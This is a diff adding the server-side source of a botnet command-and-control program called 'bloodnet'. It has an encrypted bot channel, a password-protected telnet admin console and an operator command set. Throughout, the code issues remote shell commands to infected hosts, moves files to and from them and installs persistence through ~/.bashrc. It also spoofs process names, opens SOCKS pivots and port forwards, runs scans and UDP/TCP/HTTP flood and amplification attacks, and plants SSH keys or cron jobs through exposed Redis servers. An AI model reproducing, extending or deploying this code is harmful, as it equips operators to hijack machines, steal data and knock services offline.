@@ -1,0 +1,812 @@
+namespace botnet;
+
+const TOKEN_LISTEN: u64 = 1u64
+const TOKEN_STDIN: u64 = 2u64
+const TOKEN_ADMIN_LISTEN: u64 = 3u64
+const TOKEN_BOT_BASE: u64 = 65_536u64
+const TOKEN_ADMIN_BASE: u64 = 131_072u64
+const POLL_TIMEOUT_NS: u64 = 500_000_000u64
+const ADMIN_TRIES: u64 = 3u64
+
+/// One connected (or newly accepted, not yet announced) bot.
+struct Conn {
+    raw: i32,
+    id: str,
+    host: str,
+    os: str,
+    arch: str,
+    buf: std.bytes.Bytes,
+    pending: Vec<Pending>,
+    tasks_sent: u64,
+    ch: secure.SecureChannel,
+    ready: bool,
+}
+
+/// A `get` task waiting for the bot's file payload.
+struct Pending {
+    id: u64,
+    path: str,
+}
+
+/// A telnet admin session.
+struct Admin {
+    raw: i32,
+    authed: bool,
+    state: u8,
+    tries: u64,
+    buf: std.bytes.Bytes,
+}
+
+fn reg_fd(mut poller: std.sys.Poller, fd: i32, token: u64) -> bool needs { std.sys.Poll } {
+    try {
+        std.sys.Poll.register(mut poller, fd, std.sys.Token { raw: token }, std.sys.Interest.of(.Readable))?
+        true
+    } catch {
+        std.sys.IoError { .. } => false,
+    }
+}
+
+fn dereg_fd(mut poller: std.sys.Poller, fd: i32) needs { std.sys.Poll } {
+    try { std.sys.Poll.deregister(mut poller, fd)? } catch { std.sys.IoError { .. } => () }
+}
+
+fn close_poller_quiet(mut poller: std.sys.Poller) needs { std.sys.Poll } {
+    try { std.sys.Poll.close(mut poller)? } catch { std.sys.IoError { .. } => () }
+}
+
+priv fn raw_raw_close(raw: i32) needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    std.sys.Net.close_quiet(move fd)
+}
+
+fn write_raw(raw: i32, bytes: [u8]) needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    try { std.sys.Net.send(fd, bytes)? } catch { std.sys.IoError { .. } => () }
+    let _ = std.os.into_raw(move fd)
+}
+
+fn raw_send_line(raw: i32, line: str) -> bool needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let ok: bool = try { send_line(fd, line)?; true } catch { std.sys.IoError { .. } => false }
+    let _ = std.os.into_raw(move fd)
+    ok
+}
+
+fn recv_raw(raw: i32, mut buf: std.bytes.Bytes) -> Option<u64> needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let got: Option<u64> = try { .Some(std.sys.Net.recv_upto(fd, mut buf, 65536u64)?) } catch {
+        std.sys.IoError { .. } => .None,
+    }
+    let _ = std.os.into_raw(move fd)
+    got
+}
+
+fn recv_bot(mut conns: Vec<Conn>, idx: u64) -> Option<u64> needs { std.sys.Net } {
+    let fd = std.os.from_raw(conns[idx].raw)
+    let got: Option<u64> = try { .Some(std.sys.Net.recv_upto(fd, mut conns[idx].buf, 65536u64)?) } catch {
+        std.sys.IoError { .. } => .None,
+    }
+    let _ = std.os.into_raw(move fd)
+    got
+}
+
+fn find_conn(conns: Vec<Conn>, raw: i32) -> Option<u64> {
+    for i in 0..conns.len() {
+        if conns[i].raw == raw { return .Some(i) }
+    }
+    .None
+}
+
+fn find_bot(conns: Vec<Conn>, id: str) -> Option<u64> {
+    for i in 0..conns.len() {
+        if conns[i].id == id && id.len() > 0 { return .Some(i) }
+    }
+    .None
+}
+
+fn find_admin(admins: Vec<Admin>, raw: i32) -> Option<u64> {
+    for i in 0..admins.len() {
+        if admins[i].raw == raw { return .Some(i) }
+    }
+    .None
+}
+
+/// Console output: the process's stdout plus every authenticated telnet admin.
+fn say_to(mut admins: Vec<Admin>, s: str) needs { std.sys.Stdio, std.sys.Net } {
+    try { std.sys.Stdio.write_out(std.bytes.of_str("$s\n"))? } catch { std.sys.IoError { .. } => () }
+    for i in 0..admins.len() {
+        if admins[i].authed {
+            let line = "$s\r\n"
+            write_raw(admins[i].raw, std.bytes.of_str(line).view_of())
+        }
+    }
+}
+
+fn admin_prompt(mut a: Admin) needs { std.sys.Net } {
+    write_raw(a.raw, std.bytes.of_str("bloodnet> ").view_of())
+}
+
+/// Telnet stream filter: strips IAC negotiation sequences and CR/NUL, appends text bytes
+/// (including LF) to `a.buf`. Handles sequences split across reads via `a.state`.
+fn admin_feed(mut a: Admin, data: [u8]) {
+    for i in 0..data.len() {
+        let b = data[i]
+        match a.state {
+            0u8 => {
+                if b == 255u8 {
+                    a.state = 1u8
+                } else if b == 13u8 || b == 0u8 {
+                    // drop CR and NUL; LF is kept as the line terminator
+                } else {
+                    a.buf.push_byte(b)
+                }
+            }
+            1u8 => {
+                if b == 255u8 {
+                    a.buf.push_byte(255u8)
+                    a.state = 0u8
+                } else if b == 250u8 {
+                    a.state = 3u8
+                } else if b == 251u8 || b == 252u8 || b == 253u8 || b == 254u8 {
+                    a.state = 2u8
+                } else {
+                    a.state = 0u8
+                }
+            }
+            2u8 => {
+                a.state = 0u8
+            }
+            3u8 => {
+                if b == 255u8 { a.state = 4u8 }
+            }
+            4u8 => {
+                if b == 240u8 {
+                    a.state = 0u8
+                } else if b != 255u8 {
+                    a.state = 3u8
+                }
+            }
+            _ => {
+                a.state = 0u8
+            }
+        }
+    }
+}
+
+fn preview(s: str) -> str {
+    if s.len() <= 80u64 { return s.clone() }
+    let b = s.floor_char_boundary(77u64)
+    let out = s[0..b].clone()
+    out.push("...")
+    out
+}
+
+fn send_task(mut conns: Vec<Conn>, mut admins: Vec<Admin>, idx: u64, next_task: u64, op: str, arg: str, data: str, pending_path: str) -> u64 needs { std.sys.Net, std.sys.Stdio } {
+    let task_id = next_task + 1u64
+    let msg = Message.Task { id: task_id, op: op.clone(), arg: arg.clone(), data: data.clone() }
+    let who = conns[idx].id.clone()
+    let body = std.json.encode<Message>(msg)
+    let frame = match conns[idx].ch.encrypt_frame(body) {
+        .Ok(f) => f,
+        .Err(e) => {
+            say_to(mut admins, "[-] encrypt to $who failed: $e")
+            return task_id
+        }
+    }
+    let sent = raw_send_line(conns[idx].raw, frame)
+    if !sent {
+        say_to(mut admins, "[-] send to $who failed")
+        return task_id
+    }
+    conns[idx].tasks_sent += 1u64
+    if pending_path.len() > 0 {
+        conns[idx].pending.push(Pending { id: task_id, path: pending_path.clone() })
+    }
+    let shown = if op == "exec" || op == "put" || op == "get" { "$op ${preview(arg)}" } else { op.clone() }
+    say_to(mut admins, "[>] $who #$task_id $shown")
+    task_id
+}
+
+fn drop_conn(mut conns: Vec<Conn>, mut admins: Vec<Admin>, mut poller: std.sys.Poller, idx: u64) needs { std.sys.Poll, std.sys.Net, std.sys.Stdio } {
+    let removed: Option<Conn> = try { .Some(conns.swap_remove(idx)?) } catch { std.NotFound { .. } => .None }
+    if removed is .Some(c) {
+        dereg_fd(mut poller, c.raw)
+        raw_raw_close(c.raw)
+        if c.id.len() > 0 {
+            say_to(mut admins, "[-] bot ${c.id} disconnected (${c.tasks_sent} tasks served)")
+        } else {
+            say_to(mut admins, "[-] unannounced connection closed")
+        }
+    }
+}
+
+fn drop_admin(mut admins: Vec<Admin>, mut poller: std.sys.Poller, idx: u64) needs { std.sys.Poll, std.sys.Net } {
+    let removed: Option<Admin> = try { .Some(admins.swap_remove(idx)?) } catch { std.NotFound { .. } => .None }
+    if removed is .Some(a) {
+        dereg_fd(mut poller, a.raw)
+        raw_raw_close(a.raw)
+    }
+}
+
+/// Runs the server half of the two-nonce PSK handshake for connection `idx`.
+fn handle_handshake(mut conns: Vec<Conn>, mut admins: Vec<Admin>, idx: u64, line: str, psk: [u8; 32]) -> bool
+    needs { std.sys.Net, std.sys.Stdio, std.sys.Random }
+{
+    let client_nonce: [u8; 32] = match secure.parse_hello(line) {
+        .Ok(n) => n,
+        .Err(e) => {
+            say_to(mut admins, "[!] bad handshake from fd ${conns[idx].raw}: $e")
+            return false
+        }
+    }
+    let server_nonce: [u8; 32] = try { secure.random_nonce()? } catch {
+        std.os.Errno { .. } => {
+            say_to(mut admins, "[!] OS entropy unavailable for handshake")
+            return false
+        }
+    }
+    let accept = secure.encode_accept(server_nonce)
+    if !raw_send_line(conns[idx].raw, accept) {
+        say_to(mut admins, "[!] handshake accept send failed")
+        return false
+    }
+    conns[idx].ch = secure.server_channel(psk, client_nonce, server_nonce)
+    conns[idx].ready = true
+    true
+}
+
+fn handle_bot_frame(mut conns: Vec<Conn>, mut admins: Vec<Admin>, idx: u64, line: str) needs { std.sys.Stdio, std.sys.Fs, std.sys.Net } {
+    let parsed: Option<Message> = try { .Some(std.json.decode<Message>(line)?) } catch {
+        std.json.Bad { .. } => .None,
+    }
+    if parsed is .Some(msg) {
+        match msg {
+            .Hello { id, host, os, arch, pid } => {
+                conns[idx].id = id.clone()
+                conns[idx].host = host.clone()
+                conns[idx].os = os.clone()
+                conns[idx].arch = arch.clone()
+                say_to(mut admins, "[+] bot $id online: $host ($os/$arch, claimed pid $pid)")
+            }
+            .Result { id, ok, output, data } => {
+                let who = conns[idx].id.clone()
+                let pending_at: Option<u64> = for j in 0..conns[idx].pending.len() {
+                    if conns[idx].pending[j].id == id { break .Some(j) }
+                } else {
+                    .None
+                }
+                if pending_at is .Some(pi) {
+                    let local = conns[idx].pending[pi].path.clone()
+                    let _dropped: Option<Pending> = try { Option.Some(conns[idx].pending.swap_remove(pi)?) } catch { std.NotFound { .. } => Option.None }
+                    if !ok {
+                        say_to(mut admins, "[<] $who #$id file transfer FAILED: ${preview(output)}")
+                    } else {
+                        let bytes: Option<Vec<u8>> = try { .Some(from_hex(data)?) } catch { std.Malformed { .. } => .None }
+                        if bytes is .Some(payload) {
+                            let n = payload.len()
+                            let wrote: bool = try { std.sys.Fs.write(local, payload)?; true } catch { std.sys.IoError { .. } => false }
+                            if wrote {
+                                say_to(mut admins, "[<] $who #$id saved $local ($n bytes)")
+                            } else {
+                                say_to(mut admins, "[<] $who #$id could not write $local")
+                            }
+                        } else {
+                            say_to(mut admins, "[<] $who #$id bad hex payload")
+                        }
+                    }
+                } else {
+                    let status = if ok { "ok" } else { "FAILED" }
+                    say_to(mut admins, "[<] $who #$id $status")
+                    if output.len() > 0 {
+                        say_to(mut admins, output)
+                    }
+                }
+            }
+            _ => {}
+        }
+    } else {
+        say_to(mut admins, "[!] malformed frame from fd ${conns[idx].raw}")
+    }
+}
+
+fn usage() -> str {
+    "commands:\n  list                         connected bots\n  all <shell command>          run on every bot (exec)\n  exec <id> <shell command>    run on one bot\n  put <id> <local> <remote>    upload file (hex on the wire)\n  get <id> <remote> <local>    download file to operator path\n  persist <id> | unpersist <id> install/remove ~/.bashrc launcher\n  sleep <id> <seconds>         make bot sleep, then reply\n  ping <id>                    liveness check\n  recon <id>                   host triage report
+  harden <id>                  spoof process name + disable core dumps
+  socks <id> <listen>          start a SOCKS5 pivot on the bot (ip:port)
+  forward <id> <listen> <target> start a TCP port forwarder on the bot
+  scan <id> [ip] <start> <end> blazing async TCP port scan (banner grab)
+  attack <id> udp <ip:port> <secs> [bytes]
+  attack <id> tcp <ip:port> <secs> [concurrency]
+  attack <id> http <ip:port> <path> <secs> [concurrency] [pipeline]
+  attack <id> amp <ip:port> <kind> [name] amplification probe
+  redis <id> <host:port> probe               probe an unauthenticated Redis
+  redis <id> <host:port> keys <remote> <file> write authorized_keys via Redis RDB
+  redis <id> <host:port> cron <remote> <file> write a cron line via Redis RDB\n  kill <id>                    tell bot to exit\n  shutdown                     stop the server (telnet: quit closes the session)"
+}
+
+fn handle_operator(mut conns: Vec<Conn>, mut admins: Vec<Admin>, start_task: u64, line: str) -> (bool, u64) needs { std.sys.Stdio, std.sys.Fs, std.sys.Net } {
+    let next_task = start_task
+    let (op, rest) = split_word(line)
+    match op {
+        "" => (false, next_task),
+        "help" => {
+            say_to(mut admins, usage())
+            (false, next_task)
+        }
+        "list" => {
+            let online = 0u64
+            for i in 0..conns.len() {
+                if conns[i].id.len() > 0 {
+                    online += 1u64
+                    say_to(mut admins, "  ${conns[i].id}  ${conns[i].host}  ${conns[i].os}/${conns[i].arch}  tasks=${conns[i].tasks_sent}")
+                }
+            }
+            if online == 0u64 { say_to(mut admins, "  (no bots online)") } else { say_to(mut admins, "  $online bot(s) online") }
+            (false, next_task)
+        }
+        "all" => {
+            if rest.len() == 0 {
+                say_to(mut admins, "usage: all <shell command>")
+                return (false, next_task)
+            }
+            for i in 0..conns.len() {
+                if conns[i].id.len() > 0 {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "exec", rest, "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "exec" => {
+            let (who, cmd) = split_word(rest)
+            match find_bot(conns, who) {
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "exec", cmd, "", "")
+                }
+                .None => say_to(mut admins, "no such bot: $who"),
+            }
+            (false, next_task)
+        }
+        "put" => {
+            let (who, tail) = split_word(rest)
+            let (local, remote) = split_word(tail)
+            if who.len() == 0 || local.len() == 0 || remote.len() == 0 {
+                say_to(mut admins, "usage: put <id> <local> <remote>")
+                return (false, next_task)
+            }
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    let bytes: Option<Vec<u8>> = try { .Some(std.sys.Fs.read(local)?) } catch { std.sys.IoError { .. } => .None }
+                    if bytes is .Some(payload) {
+                        let hexed = to_hex(payload)
+                        next_task = send_task(mut conns, mut admins, i, next_task, "put", remote, hexed, "")
+                    } else {
+                        say_to(mut admins, "put: cannot read local file $local")
+                    }
+                }
+            }
+            (false, next_task)
+        }
+        "get" => {
+            let (who, tail) = split_word(rest)
+            let (remote, local) = split_word(tail)
+            if who.len() == 0 || remote.len() == 0 || local.len() == 0 {
+                say_to(mut admins, "usage: get <id> <remote> <local>")
+                return (false, next_task)
+            }
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "get", remote, "", local)
+                }
+            }
+            (false, next_task)
+        }
+        "scan" => {
+            let (who, tail) = split_word(rest)
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "scan", tail, "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "attack" => {
+            let (who, tail) = split_word(rest)
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "attack", tail, "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "socks" => {
+            let (who, tail) = split_word(rest)
+            let (addr, _more) = split_word(tail)
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "socks", addr, "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "forward" => {
+            let (who, tail) = split_word(rest)
+            let (listen, tail2) = split_word(tail)
+            let (target, _more) = split_word(tail2)
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "forward", "$listen $target", "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "persist" | "unpersist" | "ping" | "kill" | "recon" | "harden" => {
+            let (who, _tail) = split_word(rest)
+            let task_op = match op {
+                "kill" => "exit",
+                _ => op,
+            }
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, task_op, "", "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "redis" => {
+            let (who, tail) = split_word(rest)
+            let (target, tail2) = split_word(tail)
+            let (mode, tail3) = split_word(tail2)
+            if who.len() == 0 || target.len() == 0 || mode.len() == 0 {
+                say_to(mut admins, "usage: redis <id> <host:port> probe | redis <id> <host:port> keys|cron <remote-path> <local-line-file>")
+                return (false, next_task)
+            }
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    if mode == "probe" {
+                        next_task = send_task(mut conns, mut admins, i, next_task, "redis", "$target|probe||", "", "")
+                    } else if mode == "keys" || mode == "cron" {
+                        let (remote_path, local_file) = split_word(tail3)
+                        if remote_path.len() == 0 || local_file.len() == 0 {
+                            say_to(mut admins, "usage: redis <id> <host:port> $mode <remote-path> <local-line-file>")
+                            return (false, next_task)
+                        }
+                        let text: Option<str> = try { .Some(std.sys.Fs.read_text(local_file)?) } catch {
+                            std.sys.IoError { .. } => .None,
+                            std.Malformed { .. } => .None,
+                        }
+                        if text is .Some(t) {
+                            let line = t.trim()
+                            let arg = "$target|$mode|$remote_path|$line"
+                            next_task = send_task(mut conns, mut admins, i, next_task, "redis", arg, "", "")
+                        } else {
+                            say_to(mut admins, "redis: cannot read local line file $local_file")
+                        }
+                    } else {
+                        say_to(mut admins, "redis: unknown mode $mode (probe|keys|cron)")
+                    }
+                }
+            }
+            (false, next_task)
+        }
+        "sleep" => {
+            let (who, tail) = split_word(rest)
+            let (secs, _more) = split_word(tail)
+            match find_bot(conns, who) {
+                .None => say_to(mut admins, "no such bot: $who"),
+                .Some(i) => {
+                    next_task = send_task(mut conns, mut admins, i, next_task, "sleep", secs, "", "")
+                }
+            }
+            (false, next_task)
+        }
+        "quit" | "exit" | "shutdown" => (true, next_task),
+        _ => {
+            say_to(mut admins, "unknown command: $op (try help)")
+            (false, next_task)
+        }
+    }
+}
+
+/// Handles one complete line from a telnet admin session.
+/// Returns (keep_session, stop_server, next_task).
+fn handle_admin_line(mut admins: Vec<Admin>, mut conns: Vec<Conn>, ai: u64, line: str, password: str, start_task: u64) -> (bool, bool, u64) needs { std.sys.Stdio, std.sys.Fs, std.sys.Net } {
+    let next_task = start_task
+    if !admins[ai].authed {
+        admins[ai].tries += 1u64
+        if password.len() > 0 && line == password {
+            admins[ai].authed = true
+            say_to(mut admins, "[*] admin authenticated")
+            admin_prompt(mut admins[ai])
+            return (true, false, next_task)
+        }
+        write_raw(admins[ai].raw, std.bytes.of_str("wrong password\r\n").view_of())
+        if admins[ai].tries >= ADMIN_TRIES {
+            write_raw(admins[ai].raw, std.bytes.of_str("too many attempts\r\n").view_of())
+            return (false, false, next_task)
+        }
+        write_raw(admins[ai].raw, std.bytes.of_str("password: ").view_of())
+        return (true, false, next_task)
+    }
+    let (op, _rest) = split_word(line)
+    if op == "" {
+        admin_prompt(mut admins[ai])
+        return (true, false, next_task)
+    }
+    if op == "quit" || op == "exit" {
+        write_raw(admins[ai].raw, std.bytes.of_str("bye\r\n").view_of())
+        return (false, false, next_task)
+    }
+    let (stop, nt) = handle_operator(mut conns, mut admins, next_task, line)
+    next_task = nt
+    if !stop {
+        admin_prompt(mut admins[ai])
+    }
+    (true, stop, next_task)
+}
+
+/// Runs the single-threaded C2 event loop: a poller over the bot listener, the optional
+/// telnet admin listener, stdin (operator console, one command per line), every bot
+/// socket and every telnet admin session.
+pub fn run_server(listen_addr: str, admin_addr: str, password: str, psk: [u8; 32]) -> u8 needs { std.sys.Host } {
+    let addr = try { parse_addr(listen_addr)? } catch {
+        std.Malformed { .. } => {
+            std.sys.Stdio.eprintln("server: bad listen address: $listen_addr (want ip:port)")
+            return 2
+        }
+    }
+    let listener: std.os.Fd = try { std.sys.Net.listen(addr, std.sys.ListenOptions { backlog: 128 })? } catch {
+        std.sys.IoError { .. } => {
+            std.sys.Stdio.eprintln("server: cannot listen on $listen_addr")
+            return 3
+        }
+    }
+    defer std.sys.Net.close_quiet(move listener)
+    let listener_raw = listener.borrow().raw_fd()
+    let admin_listen_raw: i32 = -1
+    if admin_addr.len() > 0 {
+        let aaddr = try { parse_addr(admin_addr)? } catch {
+            std.Malformed { .. } => {
+                std.sys.Stdio.eprintln("server: bad admin address: $admin_addr (want ip:port)")
+                return 2
+            }
+        }
+        if password.len() == 0 {
+            std.sys.Stdio.eprintln("server: --admin needs --password (or BLOODNET_ADMIN_PASSWORD)")
+            return 2
+        }
+        let al: std.os.Fd = try { std.sys.Net.listen(aaddr, std.sys.ListenOptions { backlog: 32 })? } catch {
+            std.sys.IoError { .. } => {
+                std.sys.Stdio.eprintln("server: cannot listen on admin address $admin_addr")
+                return 3
+            }
+        }
+        admin_listen_raw = al.borrow().raw_fd()
+        let _ = std.os.into_raw(move al)
+    }
+    let poller: std.sys.Poller = try { std.sys.Poll.open()? } catch {
+        std.sys.IoError { .. } => {
+            std.sys.Stdio.eprintln("server: poll open failed")
+            if admin_listen_raw >= 0 { raw_raw_close(admin_listen_raw) }
+            return 4
+        }
+    }
+    if !reg_fd(mut poller, listener_raw, TOKEN_LISTEN) {
+        std.sys.Stdio.eprintln("server: poll register(listener) failed")
+        close_poller_quiet(mut poller)
+        if admin_listen_raw >= 0 { raw_raw_close(admin_listen_raw) }
+        return 5
+    }
+    let admins: Vec<Admin> = Vec.new()
+    if admin_listen_raw >= 0 {
+        if !reg_fd(mut poller, admin_listen_raw, TOKEN_ADMIN_LISTEN) {
+            std.sys.Stdio.eprintln("server: poll register(admin listener) failed")
+            close_poller_quiet(mut poller)
+            raw_raw_close(admin_listen_raw)
+            return 5
+        }
+    }
+    let stdin_open = reg_fd(mut poller, 0, TOKEN_STDIN)
+    say_to(mut admins, "bloodnet C2 listening on ${std.sys.SocketAddr.text(addr)}")
+    if admin_listen_raw >= 0 { say_to(mut admins, "telnet admin console on $admin_addr") }
+    say_to(mut admins, "operator console on stdin; type help for commands")
+    let conns: Vec<Conn> = Vec.new()
+    let events: Vec<std.sys.PollEvent> = Vec.with_capacity(64)
+    let stdin_buf = std.bytes.Bytes.new()
+    let next_task: u64 = 0
+    let running = true
+    while running {
+        let _waited: u64 = try { std.sys.Poll.wait(mut poller, mut events, Option.Some(POLL_TIMEOUT_NS))? } catch {
+            std.sys.IoError { .. } => {
+                say_to(mut admins, "server: poll wait failed")
+                running = false
+                break
+            }
+        }
+        for ev in events {
+            let tok = ev.token.raw
+            if tok == TOKEN_LISTEN {
+                let sock: std.os.Fd = try { std.sys.Net.accept(listener)? } catch {
+                    std.sys.IoError { .. } => {
+                        continue
+                    }
+                }
+                let raw = sock.borrow().raw_fd()
+                let _ = std.os.into_raw(move sock)
+                if !reg_fd(mut poller, raw, TOKEN_BOT_BASE + raw.to_u64()) {
+                    say_to(mut admins, "server: poll register(socket $raw) failed")
+                    raw_raw_close(raw)
+                    continue
+                }
+                conns.push(Conn { raw, id: "", host: "", os: "", arch: "", buf: std.bytes.Bytes.new(), pending: Vec.new(), tasks_sent: 0u64, ch: secure.SecureChannel.init([0u8; 32], [0u8; 32]), ready: false })
+                say_to(mut admins, "[*] connection accepted on fd $raw")
+            } else if tok == TOKEN_ADMIN_LISTEN {
+                let lfd = std.os.from_raw(admin_listen_raw)
+                let raw: i32 = try {
+                    let sock = std.sys.Net.accept(lfd)?
+                    let r = sock.borrow().raw_fd()
+                    let _ = std.os.into_raw(move sock)
+                    r
+                } catch {
+                    std.sys.IoError { .. } => -1,
+                }
+                let _ = std.os.into_raw(move lfd)
+                if raw < 0 { continue }
+                if !reg_fd(mut poller, raw, TOKEN_ADMIN_BASE + raw.to_u64()) {
+                    say_to(mut admins, "server: poll register(admin $raw) failed")
+                    raw_raw_close(raw)
+                    continue
+                }
+                admins.push(Admin { raw, authed: false, state: 0u8, tries: 0u64, buf: std.bytes.Bytes.new() })
+                write_raw(raw, [255u8, 251u8, 1u8, 255u8, 251u8, 3u8])
+                write_raw(raw, std.bytes.of_str("\r\nbloodnet admin console\r\npassword: ").view_of())
+                say_to(mut admins, "[*] telnet admin connection on fd $raw")
+            } else if tok == TOKEN_STDIN {
+                let got: Option<u64> = try { .Some(std.sys.Stdio.read_in(mut stdin_buf)?) } catch { std.sys.IoError { .. } => .None }
+                match got {
+                    .None => {
+                        dereg_fd(mut poller, 0)
+                        say_to(mut admins, "[*] operator stdin closed; bots keep running")
+                    }
+                    .Some(0u64) => {
+                        dereg_fd(mut poller, 0)
+                        say_to(mut admins, "[*] operator stdin closed; bots keep running")
+                    }
+                    .Some(_) => {
+                        let more = true
+                        while more {
+                            let maybe_pos = find_newline(stdin_buf.view_of())
+                            match maybe_pos {
+                                .Some(pos) => {
+                                    let parsed: Option<str> = try { .Some(stdin_buf.to_str_range(0, pos)?) } catch { std.Malformed { .. } => .None }
+                                    stdin_buf.consume(pos + 1u64)
+                                    if parsed is .Some(cmdline) {
+                                        let (quit, nt) = handle_operator(mut conns, mut admins, next_task, cmdline)
+                                        next_task = nt
+                                        if quit {
+                                            running = false
+                                            more = false
+                                        }
+                                    }
+                                }
+                                .None => {
+                                    more = false
+                                }
+                            }
+                        }
+                    }
+                }
+            } else if tok >= TOKEN_ADMIN_BASE {
+                let raw = (tok - TOKEN_ADMIN_BASE).to_i32()
+                match find_admin(admins, raw) {
+                    .None => {}
+                    .Some(ai) => {
+                        let chunk = std.bytes.Bytes.new()
+                        let got = recv_raw(raw, mut chunk)
+                        if got is .Some(n) && n > 0u64 {
+                            admin_feed(mut admins[ai], chunk.view_of())
+                            let more = true
+                            while more {
+                                let maybe_pos = find_newline(admins[ai].buf.view_of())
+                                match maybe_pos {
+                                    .Some(pos) => {
+                                        let parsed: Option<str> = try { .Some(admins[ai].buf.to_str_range(0, pos)?) } catch { std.Malformed { .. } => .None }
+                                        admins[ai].buf.consume(pos + 1u64)
+                                        if parsed is .Some(cmdline) {
+                                            let (keep, stop, nt) = handle_admin_line(mut admins, mut conns, ai, cmdline, password, next_task)
+                                            next_task = nt
+                                            if !keep {
+                                                drop_admin(mut admins, mut poller, ai)
+                                                more = false
+                                            }
+                                            if stop {
+                                                running = false
+                                                more = false
+                                            }
+                                        }
+                                    }
+                                    .None => {
+                                        more = false
+                                    }
+                                }
+                            }
+                        } else {
+                            drop_admin(mut admins, mut poller, ai)
+                        }
+                    }
+                }
+            } else if tok >= TOKEN_BOT_BASE {
+                let raw = (tok - TOKEN_BOT_BASE).to_i32()
+                match find_conn(conns, raw) {
+                    .None => {}
+                    .Some(idx) => {
+                        let got = recv_bot(mut conns, idx)
+                        match got {
+                            .None => {
+                                drop_conn(mut conns, mut admins, mut poller, idx)
+                            }
+                            .Some(0u64) => {
+                                drop_conn(mut conns, mut admins, mut poller, idx)
+                            }
+                            .Some(_) => {
+                                let more = true
+                                while more {
+                                    let maybe_pos = find_newline(conns[idx].buf.view_of())
+                                    match maybe_pos {
+                                        .Some(pos) => {
+                                            let parsed: Option<str> = try { .Some(conns[idx].buf.to_str_range(0, pos)?) } catch { std.Malformed { .. } => .None }
+                                            conns[idx].buf.consume(pos + 1u64)
+                                            if parsed is .Some(frame) {
+                                                if !conns[idx].ready {
+                                                    if !handle_handshake(mut conns, mut admins, idx, frame, psk) {
+                                                        drop_conn(mut conns, mut admins, mut poller, idx)
+                                                        more = false
+                                                    }
+                                                } else {
+                                                    let opened: Option<str> = match conns[idx].ch.decrypt_frame(frame) {
+                                                        .Ok(plain) => .Some(plain),
+                                                        .Err(e) => {
+                                                            say_to(mut admins, "[!] secure frame rejected from fd ${conns[idx].raw}: $e")
+                                                            .None
+                                                        }
+                                                    }
+                                                    if opened is .Some(plain) {
+                                                        handle_bot_frame(mut conns, mut admins, idx, plain)
+                                                    } else {
+                                                        drop_conn(mut conns, mut admins, mut poller, idx)
+                                                        more = false
+                                                    }
+                                                }
+                                            }
+                                        }
+                                        .None => {
+                                            more = false
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+    say_to(mut admins, "server: stopped")
+    for i in 0..conns.len() {
+        raw_raw_close(conns[i].raw)
+    }
+    for i in 0..admins.len() {
+        raw_raw_close(admins[i].raw)
+    }
+    if admin_listen_raw >= 0 { raw_raw_close(admin_listen_raw) }
+    close_poller_quiet(mut poller)
+    let _ = stdin_open
+    0
+}
